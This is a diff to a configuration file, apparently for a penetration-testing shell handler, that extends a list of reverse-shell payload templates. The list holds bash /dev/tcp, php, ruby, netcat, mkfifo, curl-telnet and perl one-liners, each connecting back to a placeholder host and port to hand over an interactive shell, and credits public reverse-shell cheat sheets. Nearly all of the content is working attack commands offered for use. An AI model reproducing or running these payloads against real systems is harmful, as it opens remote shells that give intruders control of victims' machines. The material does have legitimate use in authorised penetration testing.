@@ -10,8 +10,11 @@ method = "auto"
 term = "xterm-256color"
 command = "/bin/bash"
 
+# thanks to:
+# https://www.revshells.com/
+# https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 [revers]
-selected = 5
+selected = 1
 revers = [
     "bash -i >& /dev/tcp/%s/%s 0>&1",
     "bash -c \"bash -i >& /dev/tcp/%s/%s 0>&1\"",
@@ -20,7 +23,11 @@ revers = [
     "php -r '$sock=fsockopen(\"%s\",%s);exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
     "ruby -rsocket -e 'f=TCPSocket.open(\"%s\",%s).to_i;exec sprintf(\"/bin/sh -i <&%%d >&%%d 2>&%%d\",f,f,f)'",
     "nc -e /bin/sh %s %s",
-    "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc %s %s >/tmp/f"
+    "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc %s %s >/tmp/f",
+    "exec 5<>/dev/tcp/%s/%s;cat <&5 | while read line; do $line 2>&5 >&5; done",
+    "0<&196;exec 196<>/dev/tcp/%s/%s; sh <&196 >&196 2>&196",
+    "C='curl -Ns telnet://%s:%s'; $C </dev/null 2>&1 | sh 2>&1 | $C >/dev/null",
+    "perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,\"%s:%s\");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'",
 ]
 
 [transfer]
